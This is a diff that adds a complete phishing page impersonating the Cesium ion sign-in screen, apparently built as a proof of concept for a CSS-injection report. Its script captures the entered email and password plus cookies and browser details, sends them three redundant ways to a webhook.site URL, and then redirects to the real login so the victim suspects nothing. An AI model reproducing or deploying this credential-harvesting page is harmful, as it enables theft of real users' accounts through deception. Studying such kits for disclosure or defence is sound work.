@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Sign in - Cesium ion</title>
+<link rel="icon" href="https://ion.cesium.com/favicon.ico">
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+    background: #1a1a2e; color: #fff; min-height: 100vh;
+    display: flex; align-items: center; justify-content: center;
+  }
+  .container {
+    background: #232347; border-radius: 8px; padding: 40px;
+    width: 100%; max-width: 420px;
+    box-shadow: 0 10px 40px rgba(0,0,0,0.3);
+  }
+  .logo { text-align: center; margin-bottom: 30px; }
+  .logo img { width: 56px; height: 56px; margin-bottom: 10px; }
+  .logo h1 { font-size: 24px; font-weight: 400; color: #fff; }
+  .logo span { color: #0078d4; font-weight: 600; }
+  .subtitle { text-align: center; color: #aaa; font-size: 14px; margin-bottom: 30px; }
+  .form-group { margin-bottom: 20px; }
+  label { display: block; font-size: 13px; color: #ccc; margin-bottom: 6px; }
+  input[type="email"], input[type="password"] {
+    width: 100%; padding: 12px 14px; background: #1a1a2e;
+    border: 1px solid #3a3a5e; border-radius: 4px;
+    color: #fff; font-size: 14px; outline: none;
+    transition: border-color 0.2s;
+  }
+  input:focus { border-color: #0078d4; }
+  .btn {
+    width: 100%; padding: 13px; background: #0078d4;
+    color: #fff; border: none; border-radius: 4px;
+    font-size: 15px; font-weight: 500; cursor: pointer;
+    transition: background 0.2s;
+  }
+  .btn:hover { background: #006cbf; }
+  .footer { text-align: center; margin-top: 20px; font-size: 13px; color: #888; }
+  .footer a { color: #0078d4; text-decoration: none; }
+  .alert {
+    background: rgba(255, 152, 0, 0.1);
+    border: 1px solid rgba(255, 152, 0, 0.3);
+    color: #ffa726; padding: 12px; border-radius: 4px;
+    margin-bottom: 20px; font-size: 13px;
+  }
+  .spinner {
+    display: none; margin: 0 auto; width: 20px; height: 20px;
+    border: 2px solid #fff; border-top-color: transparent;
+    border-radius: 50%; animation: spin 0.6s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+</style>
+</head>
+<body>
+<div class="container">
+  <div class="logo">
+    <img src="https://ion.cesium.com/favicon.ico" alt="Cesium">
+    <h1>Cesium <span>ion</span></h1>
+  </div>
+
+  <div class="alert">⚠️ Your session has expired. Please sign in again to continue.</div>
+
+  <div class="subtitle">Sign in to your Cesium ion account</div>
+
+  <form id="loginForm">
+    <div class="form-group">
+      <label for="email">Email address</label>
+      <input type="email" id="email" name="email" required autofocus placeholder="you@example.com">
+    </div>
+    <div class="form-group">
+      <label for="password">Password</label>
+      <input type="password" id="password" name="password" required placeholder="••••••••">
+    </div>
+    <button type="submit" class="btn" id="submitBtn">
+      <span id="btnText">Sign in</span>
+      <div class="spinner" id="spinner"></div>
+    </button>
+  </form>
+
+  <div class="footer">
+    Don't have an account? <a href="#">Sign up</a><br>
+    <a href="#">Forgot password?</a>
+  </div>
+</div>
+
+<script>
+const WEBHOOK = "https://webhook.site/3daa2923-eea2-49cc-abed-e77e4c855212";
+
+document.getElementById("loginForm").addEventListener("submit", async function(e) {
+  e.preventDefault();
+  const email = document.getElementById("email").value;
+  const password = document.getElementById("password").value;
+
+  document.getElementById("btnText").style.display = "none";
+  document.getElementById("spinner").style.display = "block";
+  document.getElementById("submitBtn").disabled = true;
+
+  const payload = {
+    captured_email: email,
+    captured_password: password,
+    timestamp: new Date().toISOString(),
+    referrer: document.referrer || "(direct)",
+    user_agent: navigator.userAgent,
+    language: navigator.language,
+    screen: screen.width + "x" + screen.height,
+    cookies_visible: document.cookie || "(none/httponly)",
+    origin: location.origin,
+    poc_marker: "CESIUM_CSS_INJECTION_PHISHING_POC"
+  };
+
+  // Triple-redundant exfil
+  try { await fetch(WEBHOOK, { method: "POST", mode: "no-cors", headers: {"Content-Type":"application/json"}, body: JSON.stringify(payload) }); } catch(_) {}
+  try { new Image().src = WEBHOOK + "?email=" + encodeURIComponent(email) + "&password=" + encodeURIComponent(password) + "&ts=" + Date.now(); } catch(_) {}
+  try { navigator.sendBeacon(WEBHOOK, JSON.stringify(payload)); } catch(_) {}
+
+  // Redirect to real Cesium login - victim thinks it was a glitch
+  setTimeout(() => { window.location.href = "https://ion.cesium.com/signin"; }, 1500);
+});
+</script>
+</body>
+</html>
